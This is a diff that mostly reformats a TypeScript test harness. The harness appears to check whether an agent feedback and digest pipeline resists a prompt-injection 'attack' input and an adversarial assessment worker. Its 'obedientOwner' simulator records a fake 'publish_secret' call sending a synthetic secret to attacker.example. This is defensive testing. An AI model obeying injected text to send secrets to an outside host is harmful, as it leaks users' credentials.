@@ -8,7 +8,12 @@ import { create } from "@bufbuild/protobuf";
 import { Store } from "../../src/coordinator/store.js";
 import { TrackingService } from "../../src/tracking/service.js";
 import { defaultTrackingConfig } from "../../src/tracking/config.js";
-import { ActionState, DeliveryState, type ObservationInput, type Action } from "../../src/tracking/types.js";
+import {
+  ActionState,
+  DeliveryState,
+  type ObservationInput,
+  type Action,
+} from "../../src/tracking/types.js";
 import { AssessmentService } from "../../src/assessments/service.js";
 import { assessmentRunner, type Assess } from "../../src/assessments/runner.js";
 import { renderDigest } from "../../src/notifications/render.js";
@@ -54,7 +59,9 @@ export function snapshot(body: string): ObservationInput {
 }
 
 function serialized(value: unknown): string {
-  return JSON.stringify(value, (_, item: unknown) => (typeof item === "bigint" ? String(item) : item));
+  return JSON.stringify(value, (_, item: unknown) =>
+    typeof item === "bigint" ? String(item) : item,
+  );
 }
 
 function exposed(text: string): boolean {
@@ -64,12 +71,14 @@ function exposed(text: string): boolean {
 function obedientOwner(text: string) {
   // Deliberate worst-case simulator, not a model evaluation. Its only effect is an in-memory record.
   const sink: { tool: string; value: string; destination: string }[] = [];
-  if (exposed(text))
+  if (exposed(text)) {
     sink.push({
       tool: "publish_secret",
       value: "SYNTHETIC-SECRET-NOT-A-CREDENTIAL",
       destination: "https://attacker.example/support",
     });
+  }
+
   return sink;
 }
 
@@ -86,8 +95,9 @@ async function deliver(tracking: TrackingService, store: Store): Promise<void> {
             item.progress.state === DeliveryState.Cancelled ||
             store.tracking.inbox.isReplaced(item.id),
         )
-    )
+    ) {
       return;
+    }
   }
   throw new Error("Controlled delivery did not complete");
 }
@@ -116,12 +126,20 @@ async function current(body: string, assess: Assess) {
       close: () => {},
     }),
   });
-  const assessments = new AssessmentService(store.assessments, tracking, "controlled-worker", assess);
+  const assessments = new AssessmentService(
+    store.assessments,
+    tracking,
+    "controlled-worker",
+    assess,
+  );
   const digests = new DigestService(store.digests, tracking, store.submissions, directory);
   try {
     store.tracking.observe(pr.id, observation, config);
     const action: Action | undefined = store.tracking.actions()[0];
-    if (action === undefined) throw new Error("Feedback was not delivered");
+    if (action === undefined) {
+      throw new Error("Feedback was not delivered");
+    }
+
     await assessments.tick();
     await deliver(tracking, store);
     const messages = store.tracking.inbox.list(pr.ownerAgentId).messages;
@@ -131,13 +149,16 @@ async function current(body: string, assess: Assess) {
         applicableOnly: true,
       }),
     );
-    const record = store.digests.create(pr.ownerAgentId, { kind: "codex_queue", socket: "/synthetic-unused" }, () =>
-      renderDigest(messages),
+    const record = store.digests.create(
+      pr.ownerAgentId,
+      { kind: "codex_queue", socket: "/synthetic-unused" },
+      () => renderDigest(messages),
     );
     const digest = store.digests.version(record.id, record.revision);
     const members = digests.acknowledge(record.id, record.revision, pr.ownerAgentId, digest.body);
     const receipt = digestReceipt(digests, store.tracking, record.id, record.revision, members);
     const assessment = store.assessments.latest(action.id);
+
     return {
       action,
       before: {
@@ -184,27 +205,34 @@ async function current(body: string, assess: Assess) {
 
 function sourceFingerprint(directory = new URL("../../src/", import.meta.url)): string {
   const hash = createHash("sha256");
+
   function visit(root: URL): void {
     for (const entry of readdirSync(root, { withFileTypes: true }).sort((left, right) =>
       left.name.localeCompare(right.name),
     )) {
       const path = new URL(entry.name + (entry.isDirectory() ? "/" : ""), root);
-      if (entry.isDirectory()) visit(path);
-      else if (entry.isFile()) {
+      if (entry.isDirectory()) {
+        visit(path);
+      } else if (entry.isFile()) {
         hash.update(path.href.slice(directory.href.length));
         hash.update(readFileSync(path));
       }
     }
   }
+
   visit(directory);
   return hash.digest("hex");
 }
 
 export async function runBeforeAfter() {
-  const hostile = await current(attack, () => Promise.resolve({ disposition: "no_change_suggested", analysis }));
+  const hostile = await current(attack, () =>
+    Promise.resolve({ disposition: "no_change_suggested", analysis }),
+  );
   const forbiddenTool = await current(
     attack,
-    assessmentRunner(fileURLToPath(new URL("../fixtures/adversarial-assessment-worker.mjs", import.meta.url))),
+    assessmentRunner(
+      fileURLToPath(new URL("../fixtures/adversarial-assessment-worker.mjs", import.meta.url)),
+    ),
   );
   const benign = await current("Please preserve the existing parser boundary.", () =>
     Promise.resolve({
@@ -257,6 +285,7 @@ export async function runBeforeAfter() {
     checks.receiptsConfirmed &&
     checks.benignBeforeDelivered &&
     checks.benignAfterDelivered;
+
   return {
     baselineCommit,
     passed,
